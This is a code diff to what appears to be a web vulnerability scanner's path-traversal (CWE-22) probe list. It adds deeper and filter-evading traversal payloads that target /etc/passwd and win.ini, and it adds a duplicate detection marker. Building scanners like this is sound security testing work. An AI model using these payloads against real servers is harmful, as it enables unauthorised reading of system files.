@@ -79,6 +79,7 @@ _LFI_MARKERS = (
     "[extensions]",
     "[boot loader]",
     "[mci extensions]",
+    "[mci extensions]",
     "for 16-bit app support",
 )
 
@@ -160,12 +161,23 @@ def _families(token: str) -> list[Family]:
             "lfi",
             ("lfi", "traversal", "path"),
             (
+                # The working directory of a deployed app can sit ten or more
+                # levels below the filesystem root (a packaged build, a deep
+                # project path, Tomcat's temporary directory). Shallow probes
+                # only escape into the project itself and never reach a system
+                # file, so the deepest forms come first and stay inside the
+                # fast profile's payload budget.
+                "../../../../../../../../../../windows/win.ini",
+                "../../../../../../../../../../etc/passwd",
+                "..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\windows\\win.ini",
+                "../../../../../../../etc/passwd",
                 "../../../../etc/passwd",
                 "../../../../../etc/passwd",
                 "..\\..\\..\\..\\windows\\win.ini",
                 "..\\..\\..\\..\\..\\windows\\win.ini",
-                "....//....//....//etc/passwd",
-                "..%2f..%2f..%2f..%2fetc/passwd",
+                "....//....//....//....//....//....//....//....//etc/passwd",
+                "..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd",
+                "C:\\Windows\\win.ini",
                 "/etc/passwd",
             ),
             "CWE-22",
